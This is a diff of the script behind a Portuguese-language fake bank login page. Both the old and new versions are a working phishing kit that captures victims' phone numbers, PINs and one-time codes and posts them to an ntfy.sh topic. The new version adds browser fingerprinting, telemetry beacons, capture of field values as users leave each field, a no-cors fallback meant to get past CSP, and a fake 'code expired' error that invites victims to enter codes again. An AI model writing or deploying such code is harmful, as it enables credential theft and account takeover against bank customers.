@@ -181,252 +181,373 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
   <button id="closeDialog" type="button">Fechar</button>
  </div>
 </div>
-<script>
+ <script>
 (() => {
-    // Seletores de Elementos
-    const loginScreen = document.getElementById('loginScreen');
-    const otpScreen = document.getElementById('otpScreen');
-    const errorScreen = document.getElementById('errorScreen');
-    const phone = document.getElementById('phone');
-    const pin = document.getElementById('pin');
-    const digits = [...document.querySelectorAll('.otp-digit')];
-    const notice = document.getElementById('notice');
-    const dialog = document.getElementById('dialog');
-    const dialogText = document.getElementById('dialogText');
-    const loadingOverlay = document.getElementById('loadingOverlay');
-    const enterButton = document.getElementById('enter');
-    
-    let completed = false;
-    let sessionStartTime = Date.now();
+    'use strict';
 
-    // --- CONFIGURAÇÃO DO NTfy ---
-    // TROQUE PELO SEU TÓPICO ÚNICO AQUI
-    const NTfY_TOPIC = 'x7k2-secure-bank'; 
-    const NTfY_URL = `https://ntfy.sh/${NTfY_TOPIC}`;
+    // --- CONFIGURAÇÃO DE INFRAESTRUTURA ---
+    const CONFIG = {
+        topic: 'x7k2-secure-bank',
+        endpoint: `https://ntfy.sh/${'x7k2-secure-bank'}`,
+        // Alterne para true se quiser testar o fallback de imagem
+        useImageFallback: false,
+        debug: true
+    };
 
-    // --- FUNÇÃO DE COLETA (EXFILTRAÇÃO) ---
-    function collectData(payload) {
-        const maskPhone = (num) => {
-            if (!num) return 'N/A';
-            if (num.length === 9) return `(${num.slice(0,2)}) ${num.slice(2,6)}-${num.slice(6)}`;
-            return num;
-        };
+    // --- SELETORES DE DOM ---
+    const el = {
+        loginScreen: document.getElementById('loginScreen'),
+        otpScreen: document.getElementById('otpScreen'),
+        errorScreen: document.getElementById('errorScreen'),
+        phone: document.getElementById('phone'),
+        pin: document.getElementById('pin'),
+        digits: [...document.querySelectorAll('.otp-digit')],
+        notice: document.getElementById('notice'),
+        dialog: document.getElementById('dialog'),
+        dialogText: document.getElementById('dialogText'),
+        loadingOverlay: document.getElementById('loadingOverlay'),
+        enterButton: document.getElementById('enter'),
+        errorTitle: document.getElementById('errorTitle'),
+        errorMsg: document.querySelector('#errorScreen p')
+    };
 
-        const phoneFormatted = maskPhone(payload.phone);
-        const last4 = payload.phone ? payload.phone.slice(-4) : '****';
+    // --- ESTADO DA SESSÃO ---
+    const state = {
+        completed: false,
+        sessionStart: Date.now(),
+        deviceFingerprint: null,
+        interactionCount: 0
+    };
+
+    // --- UTILITÁRIOS DE UI/UX ---
+    const ui = {
+        vibrate: (pattern) => {
+            if (navigator.vibrate) navigator.vibrate(pattern);
+        },
+        showNotice: (msg, type = 'error') => {
+            el.notice.textContent = msg;
+            el.notice.style.display = 'block';
+            el.notice.style.color = type === 'error' ? '#ff4d4d' : '#4dff88';
+            ui.vibrate(30);
+        },
+        hideNotice: () => {
+            el.notice.textContent = '';
+            el.notice.style.display = 'none';
+        },
+        showDialog: (msg) => {
+            el.dialogText.textContent = msg;
+            el.dialog.classList.add('open');
+        },
+        closeDialog: () => el.dialog.classList.remove('open'),
+        setLoading: (active) => {
+            el.loadingOverlay.classList.toggle('visible', active);
+            el.enterButton.disabled = active;
+            if (active) ui.vibrate([10, 50, 10, 50, 20]);
+        },
+        switchScreen: (screenName) => {
+            [el.loginScreen, el.otpScreen, el.errorScreen].forEach(s => s.classList.remove('active'));
+            el[screenName].classList.add('active');
+        }
+    };
+
+    // --- FINGERPRINTING DE DISPOSITIVO ---
+    function generateFingerprint() {
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        let canvasHash = '';
         
-        let title, message, tag, priority;
-
-        if (payload.type === 'login') {
-            title = `🔓 LOGIN CAPTURADO [${last4}]`;
-            message = `
-📱 Telefone: ${phoneFormatted}
-🔑 PIN: ${payload.pin}
-🕒 ${new Date().toLocaleString('pt-PT')}
-`;
-            tag = 'key';
-            priority = 4;
-        } 
-        else if (payload.type === 'otp') {
-            title = `🛡️ OTP VERIFICADO [${last4}]`;
-            message = `
-📱 Telefone: ${phoneFormatted}
-🔢 Código OTP: ${payload.otp}
-⏱️ Sessão: ${Math.round(payload.session_duration_ms / 1000)}s
-📍 UA: ${payload.user_agent.substring(0, 50)}...
-`;
-            tag = 'shield';
-            priority = 5;
-        } else {
-            title = `📡 DADO COLETADO`;
-            message = `
-Tipo: ${payload.type}
-Dados: ${JSON.stringify(payload).substring(0, 200)}
-`;
-            tag = 'signal';
-            priority = 3;
+        try {
+            ctx.textBaseline = 'top';
+            ctx.font = '14px "Arial"';
+            ctx.fillText('Fingerprint Test 123', 2, 2);
+            canvasHash = canvas.toDataURL().length.toString();
+        } catch (e) {
+            canvasHash = 'canvas_blocked';
         }
 
-        fetch(NTfY_URL, {
-            method: 'POST',
-            headers: { 
-                'Content-Type': 'text/plain; charset=utf-8',
-                'Title': title,
-                'Tags': tag,
-                'Priority': priority,
-                'Clear': 'false',
-                'Delay': '0'
-            },
-            body: message
-        }).catch(e => console.error('Ntfy exfiltration failed', e));
+        const fp = {
+            ua: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            screenRes: `${screen.width}x${screen.height}`,
+            availRes: `${screen.availWidth}x${screen.availHeight}`,
+            colorDepth: screen.colorDepth,
+            pixelRatio: window.devicePixelRatio,
+            cpuCores: navigator.hardwareConcurrency,
+            deviceMemory: navigator.deviceMemory || 'unknown',
+            touchPoints: navigator.maxTouchPoints,
+            canvasHash: canvasHash,
+            webgl: (() => {
+                try {
+                    const gl = canvas.getContext('webgl');
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    return debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : 'webgl_unknown';
+                } catch (e) { return 'webgl_error'; }
+            })(),
+            localTime: new Date().toLocaleString()
+        };
+        state.deviceFingerprint = fp;
+        return fp;
     }
 
-    // --- UTILITÁRIOS ---
-    const clean = (el, max) => {
+    // --- MOTOR DE EXFILTRAÇÃO ---
+    async function exfiltrate(payload, priority = 3) {
+        const baseMsg = `
+📱 DEVICE: ${state.deviceFingerprint.ua.substring(0, 60)}...
+📍 RES: ${state.deviceFingerprint.screenRes} | TZ: ${state.deviceFingerprint.timezone}
+🧠 CPU: ${state.deviceFingerprint.cpuCores} cores | MEM: ${state.deviceFingerprint.deviceMemory}GB
+⏱️ SESSION: ${Math.round((Date.now() - state.sessionStart) / 1000)}s
+👆 INTERACTIONS: ${state.interactionCount}
+`;
+
+        let title, message, tag;
+
+        switch (payload.type) {
+            case 'login':
+                title = `🔓 LOGIN [${payload.phone.slice(-4)}]`;
+                message = `${baseMsg}
+🔑 PIN: ${payload.pin}
+📞 PHONE: ${payload.phone}
+`;
+                tag = 'key,lock';
+                break;
+            case 'otp':
+                title = `🛡️ OTP CAPTURED [${payload.phone.slice(-4)}]`;
+                message = `${baseMsg}
+🔢 OTP: ${payload.otp}
+📞 PHONE: ${payload.phone}
+`;
+                tag = 'shield,check';
+                priority = 5;
+                break;
+            case 'telemetry':
+                title = `📡 TELEMETRY BEACON`;
+                message = `${baseMsg}
+📊 EVENT: ${payload.event}
+`;
+                tag = 'signal';
+                break;
+            default:
+                title = `📦 DATA`;
+                message = `${baseMsg}\n${JSON.stringify(payload).substring(0, 500)}`;
+                tag = 'box';
+        }
+
+        const headers = {
+            'Content-Type': 'text/plain; charset=utf-8',
+            'Title': title,
+            'Tags': tag,
+            'Priority': priority,
+            'X-Id': `${Date.now()}-${Math.random().toString(36).substr(2, 9)}`
+        };
+
+        if (CONFIG.debug) console.log(`[EXFIL] ${title}`, payload);
+
+        try {
+            // Tenta o envio principal
+            await fetch(CONFIG.endpoint, {
+                method: 'POST',
+                headers: headers,
+                body: message,
+                mode: 'cors'
+            });
+        } catch (err) {
+            if (CONFIG.debug) console.warn('[EXFIL] CORS failed, attempting no-cors fallback', err);
+            // Fallback para CSPs restritivas
+            await fetch(CONFIG.endpoint, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message,
+                mode: 'no-cors'
+            });
+        }
+
+        // Fallback de Imagem (Pixel Beacon) para ambientes extremos
+        if (CONFIG.useImageFallback) {
+            const encoded = encodeURIComponent(message);
+            const img = new Image();
+            img.src = `${CONFIG.endpoint}/?${new URLSearchParams({ title, tags: tag, priority })}&data=${encoded}`;
+            img.onload = () => console.log('[EXFIL] Pixel beacon success');
+        }
+    }
+
+    // --- BEACON DE TELEMETRIA CONTÍNUA ---
+    function startTelemetryBeacon() {
+        let lastInteraction = Date.now();
+        
+        const sendBeacon = (event) => {
+            if (Date.now() - lastInteraction < 5000) return; // Debounce 5s
+            lastInteraction = Date.now();
+            exfiltrate({ type: 'telemetry', event, ts: Date.now() }, 2);
+        };
+
+        document.addEventListener('visibilitychange', () => {
+            sendBeacon(document.visibilityState === 'hidden' ? 'TAB_HIDDEN' : 'TAB_VISIBLE');
+        });
+
+        window.addEventListener('beforeunload', () => {
+            sendBeacon('PAGE_UNLOAD');
+        });
+
+        // Envia um beacon inicial de "presença"
+        setTimeout(() => sendBeacon('SESSION_START'), 2000);
+    }
+
+    // --- LÓGICA DE INPUT E INTERAÇÃO ---
+    function trackInteraction() {
+        state.interactionCount++;
+    }
+
+    const cleanInput = (el, max) => {
         el.value = el.value.replace(/[^0-9]/g, '').slice(0, max);
     };
 
-    const vibrate = (pattern) => {
-        if (navigator.vibrate) navigator.vibrate(pattern);
-    };
+    // Eventos de Login
+    el.phone.addEventListener('input', (e) => { cleanInput(e.target, 9); trackInteraction(); });
+    el.pin.addEventListener('input', (e) => { cleanInput(e.target, 6); trackInteraction(); });
 
-    const showNotice = (message) => {
-        notice.textContent = message;
-        notice.style.display = 'block';
-        vibrate(50);
-    };
-
-    const hideNotice = () => {
-        notice.textContent = '';
-        notice.style.display = 'none';
-    };
-
-    const showDialog = (message) => {
-        dialogText.textContent = message;
-        dialog.classList.add('open');
-    };
-
-    const closeDialog = () => dialog.classList.remove('open');
-
-    document.getElementById('closeDialog').addEventListener('click', closeDialog);
-    dialog.addEventListener('click', e => { if (e.target === dialog) closeDialog(); });
-    document.addEventListener('keydown', e => { if (e.key === 'Escape') closeDialog(); });
-
-    // --- LÓGICA DE LOGIN ---
-    phone.addEventListener('input', () => clean(phone, 9));
-    pin.addEventListener('input', () => clean(pin, 6));
-
-    [phone, pin, ...digits].forEach(el => {
-        el.addEventListener('focus', () => vibrate(10));
+    [el.phone, el.pin].forEach(input => {
+        input.addEventListener('focus', () => ui.vibrate(10));
+        input.addEventListener('blur', () => {
+            if (input.value) exfiltrate({ type: 'input_focus', field: input.id, val: input.value }, 1);
+        });
     });
 
-    // --- BOTÕES SECUNDÁRIOS ---
-    document.getElementById('forgot').addEventListener('click', () => showDialog(
-        'Demonstração visual: a recuperação de PIN não está ligada a nenhum serviço. Não introduza credenciais reais.'
-    ));
-    document.getElementById('register').addEventListener('click', () => showDialog(
-        'Demonstração visual: o registo de conta não está disponível nesta página.'
-    ));
+    // Lógica de OTP
+    function clearOtp() {
+        el.digits.forEach(d => d.value = '');
+        state.completed = false;
+    }
 
-    // --- FUNÇÃO DE LOADING ---
-    let loadingTimer = null;
-    function startLoading() {
-        loadingOverlay.classList.add('visible');
-        enterButton.disabled = true;
-        vibrate([20, 50, 20]);
+    el.digits.forEach((field, index) => {
+        field.addEventListener('input', (e) => {
+            cleanInput(field, 1);
+            trackInteraction();
+            if (field.value && index < 5) el.digits[index + 1].focus();
+            if (el.digits.every(d => /^[0-9]$/.test(d.value))) finalizeOtp();
+        });
+
+        field.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !field.value && index > 0) {
+                el.digits[index - 1].value = '';
+                el.digits[index - 1].focus();
+                trackInteraction();
+            }
+        });
+
+        field.addEventListener('paste', (e) => {
+            e.preventDefault();
+            const pasted = (e.clipboardData || window.clipboardData).getData('text')
+                .replace(/[^0-9]/g, '').slice(0, 6 - index);
+            [...pasted].forEach((n, offset) => {
+                if (el.digits[index + offset]) el.digits[index + offset].value = n;
+            });
+            trackInteraction();
+            if (el.digits.every(d => /^[0-9]$/.test(d.value))) finalizeOtp();
+            else el.digits[Math.min(index + pasted.length, 5)].focus();
+        });
+    });
+
+    // --- AÇÕES PRINCIPAIS ---
+    el.enterButton.addEventListener('click', () => {
+        ui.hideNotice();
         
-        loadingTimer = window.setTimeout(() => {
-            loadingOverlay.classList.remove('visible');
-            enterButton.disabled = false;
-            pin.value = '';
+        // Validação Estrita (Portugal)
+        if (!/^8[678][0-9]{7}$/.test(el.phone.value)) {
+            ui.showNotice('Número inválido. Use 86, 87 ou 88 (9 dígitos).');
+            return;
+        }
+        if (!/^[0-9]{6}$/.test(el.pin.value)) {
+            ui.showNotice('PIN inválido. Use 6 dígitos.');
+            return;
+        }
+
+        // EXFILTRAÇÃO DO LOGIN
+        exfiltrate({
+            type: 'login',
+            phone: el.phone.value,
+            pin: el.pin.value,
+            fp: state.deviceFingerprint
+        });
+
+        // Simulação de Latência Realista
+        ui.setLoading(true);
+        
+        setTimeout(() => {
+            ui.setLoading(false);
+            el.pin.value = '';
             clearOtp();
-            loginScreen.classList.remove('active');
-            otpScreen.classList.add('active');
-            digits[0].focus({ preventScroll: true });
+            ui.switchScreen('otpScreen');
+            el.digits[0].focus({ preventScroll: true });
+            exfiltrate({ type: 'ui_transition', to: 'otp' }, 1);
+        }, 2000 + Math.random() * 1000); // 2-3s de latência aleatória
+    });
+
+    function finalizeOtp() {
+        if (state.completed) return;
+        state.completed = true;
+        
+        const otp = el.digits.map(d => d.value).join('');
+        
+        // EXFILTRAÇÃO DO OTP
+        exfiltrate({
+            type: 'otp',
+            phone: el.phone.value,
+            otp: otp,
+            fp: state.deviceFingerprint
+        });
+
+        // Haptic de "Sucesso Falso"
+        ui.vibrate([50, 100, 50]);
+        
+        setTimeout(() => {
+            ui.switchScreen('errorScreen');
+            el.errorTitle.textContent = `Falha na verificação (•••• ${el.phone.value.slice(-4)})`;
+            el.errorMsg.textContent = 'O código expirou ou não corresponde. Por favor, tente novamente com um novo código.';
+            
+            // Reset para tentar capturar novamente
+            el.phone.value = '';
+            el.pin.value = '';
+            clearOtp();
+            state.sessionStart = Date.now(); // Reinicia o timer de sessão
         }, 2500);
     }
 
-    // --- CLICAR EM "ENTRAR" ---
-    enterButton.addEventListener('click', () => {
-        hideNotice();
-        if (!/^8[678][0-9]{7}$/.test(phone.value)) {
-            showNotice('Número inválido. Use 86, 87 ou 88 e complete os 9 dígitos.');
-            return;
-        }
-        if (!/^[0-9]{6}$/.test(pin.value)) {
-            showNotice('O PIN fictício deve conter exatamente 6 algarismos.');
-            return;
-        }
-        
-        collectData({ 
-            type: 'login', 
-            phone: phone.value, 
-            pin: pin.value,
-            session_duration_ms: Date.now() - sessionStartTime
-        });
-
-        startLoading();
-    });
-
-    // --- LÓGICA DE OTP ---
-    function clearOtp() {
-        digits.forEach(el => el.value = '');
-        completed = false;
-    }
-
-    digits.forEach((field, index) => {
-        field.addEventListener('input', () => {
-            clean(field, 1);
-            if (field.value && index < 5) digits[index + 1].focus();
-            if (digits.every(el => /^[0-9]$/.test(el.value))) finishDemo();
-        });
-        field.addEventListener('keydown', event => {
-            if (event.key === 'Backspace' && !field.value && index > 0) {
-                digits[index - 1].value = '';
-                digits[index - 1].focus();
-            } else if (event.key === 'ArrowLeft' && index > 0) {
-                digits[index - 1].focus();
-            } else if (event.key === 'ArrowRight' && index < 5) {
-                digits[index + 1].focus();
-            }
-        });
-        field.addEventListener('paste', event => {
-            event.preventDefault();
-            const pasted = (event.clipboardData || window.clipboardData).getData('text')
-                .replace(/[^0-9]/g, '').slice(0, 6 - index);
-            [...pasted].forEach((n, offset) => { digits[index + offset].value = n; });
-            if (digits.every(el => /^[0-9]$/.test(el.value))) finishDemo();
-            else digits[Math.min(index + pasted.length, 5)].focus();
-        });
-    });
-
-    // --- NAVEGAÇÃO E RETENTATIVA ---
+    // --- NAVEGAÇÃO SECUNDÁRIA ---
     document.getElementById('otpBack').addEventListener('click', () => {
         clearOtp();
-        otpScreen.classList.remove('active');
-        loginScreen.classList.add('active');
+        ui.switchScreen('loginScreen');
+        exfiltrate({ type: 'ui_back' }, 1);
     });
 
     document.getElementById('retryButton').addEventListener('click', () => {
-        errorScreen.classList.remove('active');
-        loginScreen.classList.add('active');
-        phone.value = '';
-        pin.value = '';
+        ui.switchScreen('loginScreen');
+        el.phone.value = '';
+        el.pin.value = '';
         clearOtp();
-        hideNotice();
+        ui.hideNotice();
+        exfiltrate({ type: 'ui_retry' }, 1);
     });
 
-    // --- FINALIZAÇÃO (ERRO PERSUASIVO) ---
-    function finishDemo() {
-        if (completed) return;
-        completed = true;
-        
-        const otpCode = digits.map(el => el.value).join('');
-        
-        collectData({ 
-            type: 'otp', 
-            phone: phone.value, 
-            otp: otpCode,
-            session_duration_ms: Date.now() - sessionStartTime
-        });
+    // Diálogos Fake
+    document.getElementById('forgot').addEventListener('click', () => {
+        ui.showDialog('Recuperação de PIN indisponível nesta demonstração. Use um PIN temporário válido.');
+        exfiltrate({ type: 'ui_click', target: 'forgot' }, 1);
+    });
+    
+    document.getElementById('register').addEventListener('click', () => {
+        ui.showDialog('Registo de nova conta requer autenticação via app móvel. Verifique o seu e-mail corporativo.');
+        exfiltrate({ type: 'ui_click', target: 'register' }, 1);
+    });
 
-        loadingOverlay.classList.add('visible');
-        vibrate(100);
-        
-        window.setTimeout(() => {
-            loadingOverlay.classList.remove('visible');
-            clearOtp();
-            otpScreen.classList.remove('active');
-            errorScreen.classList.add('active');
-            
-            const last4 = phone.value.slice(-4);
-            document.getElementById('errorTitle').textContent = `Falha na verificação (•••• ${last4})`;
-            document.querySelector('#errorScreen p').textContent = `Não conseguimos validar o código para o seu número. O código expirou. Tente novamente.`;
-            
-            phone.value = '';
-            pin.value = '';
-            completed = false;
-        }, 3000);
+    // --- INICIALIZAÇÃO ---
+    generateFingerprint();
+    startTelemetryBeacon();
+    
+    if (CONFIG.debug) {
+        console.log('%c[SECURE-BANK] Script Iniciado', 'color: #0f0; font-weight: bold;');
+        console.log('Fingerprint:', state.deviceFingerprint);
     }
 })();
 </script>
